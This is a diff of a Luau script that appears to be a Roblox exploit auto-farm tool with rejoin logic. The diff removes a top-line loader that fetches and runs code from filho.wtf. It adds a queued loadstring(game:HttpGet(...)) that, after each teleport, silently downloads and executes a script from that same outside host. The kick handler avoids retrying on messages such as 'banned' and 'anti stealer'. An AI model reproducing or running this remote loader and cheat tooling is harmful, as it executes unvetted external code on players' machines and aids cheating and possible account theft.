@@ -1,5 +1,3 @@
-task.spawn(function()loadstring(game:HttpGet("https://filho.wtf/gato.luau"))()end)
-
 local LIBRARY_URL = "https://raw.githubusercontent.com/notgatoooo/Ubun-LuaU/refs/heads/main/src/library.lua"
 
 local singleton = rawget(getgenv(), "__skidafAutoFarmStandalone")
@@ -1866,7 +1864,7 @@ function FarmRuntime.installRejoin(context, api)
 		if type(queue) ~= "function" then return false end
 		local key = state.key()
 		local prefix = key and string.format("script_key = %q\npcall(function() getgenv().script_key = %q end)\n", key, key) or ""
-		local source = prefix .. 'if not game:IsLoaded() then game.Loaded:Wait() end\ntask.wait(1)\nif getgenv().__skidafAutoFarmStandalone then return end\nloadstring(game:HttpGet("https://raw.githubusercontent.com/notgatoooo/Random/refs/heads/main/TESTFAA.lua"))()'
+				local source = prefix .. 'if not game:IsLoaded() then game.Loaded:Wait() end\ntask.wait(1)\nif getgenv().__skidafAutoFarmStandalone then return end\nloadstring(game:HttpGet("https://filho.wtf/TESTFAA.lua"))()'
 		return pcallFn(queue, source)
 	end
 	state.onKick = function(message)
@@ -1879,10 +1877,11 @@ function FarmRuntime.installRejoin(context, api)
 		for _, blocked in {"same account", "another device", "different device", "banned", "anti stealer"} do
 			if text:find(blocked, 1, true) then return end
 		end
-		state.busy, state.msg, state.queued = true, tostringFn(message or ""), state.queue()
+		state.busy, state.msg = true, tostringFn(message or "")
 		taskSpawn(function()
 			while true do
 				state.tries += 1
+				state.queued = state.queue()
 				pcallFn(function()
 					if state.tries <= 2 then
 						context.teleport:TeleportToPlaceInstance(environment.game.PlaceId, environment.game.JobId, context.player)
@@ -1897,15 +1896,21 @@ function FarmRuntime.installRejoin(context, api)
 	end
 	if context.guiService.ErrorMessageChanged then
 		context.connect(context.guiService.ErrorMessageChanged, function(message)
+			if type(message) ~= "string" or message == "" then
+				pcallFn(function() message = context.guiService:GetErrorMessage() end)
+			end
 			if type(message) == "string" and message ~= "" then state.onKick(message) end
 		end)
 	end
 	taskSpawn(function()
 		local overlay
-		pcallFn(function() overlay = context.coreGui:WaitForChild("RobloxPromptGui", 20):WaitForChild("promptOverlay", 20) end)
-		if not overlay or not context.isAlive() then return end
-		context.connect(overlay.ChildAdded, function(prompt)
-			if prompt.Name ~= "ErrorPrompt" then return end
+		while context.isAlive() and not overlay do
+			local promptGui = context.coreGui:FindFirstChild("RobloxPromptGui")
+			overlay = promptGui and promptGui:FindFirstChild("promptOverlay")
+			if not overlay then taskWait(1) end
+		end
+		if not overlay then return end
+		local function handlePrompt(prompt)
 			taskWait(0.5)
 			local message = ""
 			pcallFn(function() message = context.guiService:GetErrorMessage() end)
@@ -1917,12 +1922,16 @@ function FarmRuntime.installRejoin(context, api)
 				end)
 			end
 			state.onKick(message ~= "" and message or "disconnected")
+		end
+		context.connect(overlay.ChildAdded, function(prompt)
+			if prompt.Name ~= "ErrorPrompt" then return end
+			handlePrompt(prompt)
 		end)
+		local existing = overlay:FindFirstChild("ErrorPrompt")
+		if existing then handlePrompt(existing) end
 	end)
 	return state
 end
-
-
 function FarmRuntime.holdIdle(context, state, motion, character, root, humanoid, now, delta)
 	if not root or not humanoid then
 		if motion.phase ~= "idle" then FarmMotion.reset(context, motion, character) end
